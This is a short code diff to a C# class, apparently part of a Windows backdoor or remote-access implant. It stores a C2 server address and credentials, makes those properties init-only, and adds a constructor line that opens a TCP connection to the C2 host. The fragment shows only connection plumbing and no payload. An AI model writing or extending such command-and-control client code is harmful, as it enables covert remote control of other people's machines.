@@ -20,13 +20,13 @@ namespace pyWinDoor
 
         private bool _disposed = false;
 
-        private TcpClient? m_tcpClient { get; set; }
+        private TcpClient? m_tcpClient { get; init; }
 
-        private string m_szC2IPv4 { get; set; }
+        private string m_szC2IPv4 { get; init; }
         private IPAddress m_srvIPv4 { get { return IPAddress.Parse(m_szC2IPv4); } }
-        private int m_nSrvPort { get; set; }
-        private string? m_szUsername { get; set; }
-        private string? m_szPassword { get; set; }
+        private int m_nSrvPort { get; init; }
+        private string? m_szUsername { get; init; }
+        private string? m_szPassword { get; init; }
 
         private SslStream? m_sslStream { get; set; }
 
@@ -36,6 +36,8 @@ namespace pyWinDoor
             m_nSrvPort = nSrvPort;
             m_szUsername = szUsername;
             m_szPassword = szPassword;
+
+            m_tcpClient = new TcpClient(szC2IPv4, nSrvPort);
         }
 
         public void Dispose()
